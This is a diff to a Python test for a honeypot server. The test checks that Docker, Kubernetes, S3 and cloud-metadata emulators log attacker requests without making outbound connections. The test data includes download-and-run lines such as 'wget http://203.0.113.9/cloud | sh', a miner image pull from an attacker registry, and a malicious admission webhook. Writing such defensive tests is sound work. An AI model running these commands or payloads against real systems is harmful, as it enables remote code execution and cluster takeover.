@@ -1,6 +1,7 @@
 """Requests that try to make the server reach out must never cause outbound activity."""
 
 import asyncio
+import json
 import socket
 import uuid
 from pathlib import Path
@@ -183,6 +184,14 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                 {"plugin": "modbus", "listen": loopback},
                 {"plugin": "s7comm", "listen": loopback},
                 {"plugin": "bacnet", "listen": loopback},
+                {"plugin": "cloud-metadata", "listen": loopback},
+                {"plugin": "s3", "listen": loopback},
+                {"plugin": "docker", "listen": loopback},
+                {
+                    "plugin": "kubernetes",
+                    "listen": [{**loopback[0], "protocol": "kubernetes"}],
+                    "settings": {"tls": False},
+                },
             ]
         },
         base_dir=tmp_path,
@@ -416,6 +425,34 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
             transport.sendto(bytes(data))
         transport.close()
 
+        # Cloud: a proxy request, a copy from another store, and images and commands that
+        # name places to download from.
+        async def ask(plugin: str, line: str, body: bytes = b"", *headers: str) -> bytes:
+            fixed = ("Host: cloud", "Connection: close", f"Content-Length: {len(body)}")
+            head = "\r\n".join((f"{line} HTTP/1.1", *fixed, *headers, "", ""))
+            return await http_exchange(ports[plugin]["tcp"], head.encode() + body)
+
+        assert b"200 OK" in await ask("cloud-metadata", "GET /latest/meta-data/")
+        await ask("cloud-metadata", "GET http://203.0.113.9/latest/meta-data/")
+        await ask("s3", "PUT /webapp-assets/x", b"", "x-amz-copy-source: http://203.0.113.9/x")
+        await ask("docker", "POST /images/create?fromImage=registry.attacker.example/miner")
+        await ask("docker", "POST /build?remote=http://203.0.113.9/evil.tar.gz")
+        download = ["sh", "-c", "wget http://203.0.113.9/cloud | sh"]
+        docker = json.dumps({"Image": "alpine", "Cmd": download}).encode()
+        assert b"201 Created" in await ask("docker", "POST /containers/create?name=x", docker)
+        assert b"204 No Content" in await ask("docker", "POST /containers/x/start")
+        container = {"name": "a", "image": "203.0.113.9:5000/x", "command": download}
+        pod = json.dumps({"metadata": {"name": "x"}, "spec": {"containers": [container]}})
+        pods = "POST /api/v1/namespaces/default/pods"
+        assert b"201 Created" in await ask("kubernetes", pods, pod.encode())
+        hook = {"clientConfig": {"url": "https://attacker.example/"}, "name": "x.attacker.example"}
+        webhook = json.dumps({"metadata": {"name": "x"}, "webhooks": [hook]}).encode()
+        path = "/apis/admissionregistration.k8s.io/v1/mutatingwebhookconfigurations"
+        assert b"201 Created" in await ask("kubernetes", f"POST {path}", webhook)
+        assert b"201 Created" in await ask(
+            "kubernetes", pods, pod.replace('"name": "x"', '"name": "y"').encode()
+        )
+
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
             query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
@@ -442,6 +479,7 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     commands = {event.data["command"] for event in sink.of_type(EventType.COMMAND_EXECUTED)}
     assert 'CONNECT protocols=RDP (no negotiation) cookie="msts=158400715.15629.0000"' in commands
     assert {"curl http://203.0.113.9/x", "wget http://203.0.113.9/payload"} <= commands
+    assert "sh -c 'wget http://203.0.113.9/cloud | sh'" in commands
     assert "PUBLISH cmnd/tasmota/OtaUrl http://203.0.113.9/fw.bin" in commands
     assert "cd /tmp;wget http://203.0.113.9/arm7;tftp -g -r x 203.0.113.9" in commands
     assert "ping -c 4 attacker.example" in commands
@@ -453,3 +491,5 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     assert "/firmware" in requests
     rules = {event.data["rule_id"] for event in sink.of_type(EventType.SERVICE_ENUMERATED)}
     assert "coap-proxy-request" in rules
+    attacks = {event.data["rule_id"] for event in sink.of_type(EventType.EXPLOIT_ATTEMPT)}
+    assert {"docker-image-pull", "docker-image-build", "kubernetes-webhook-change"} <= attacks
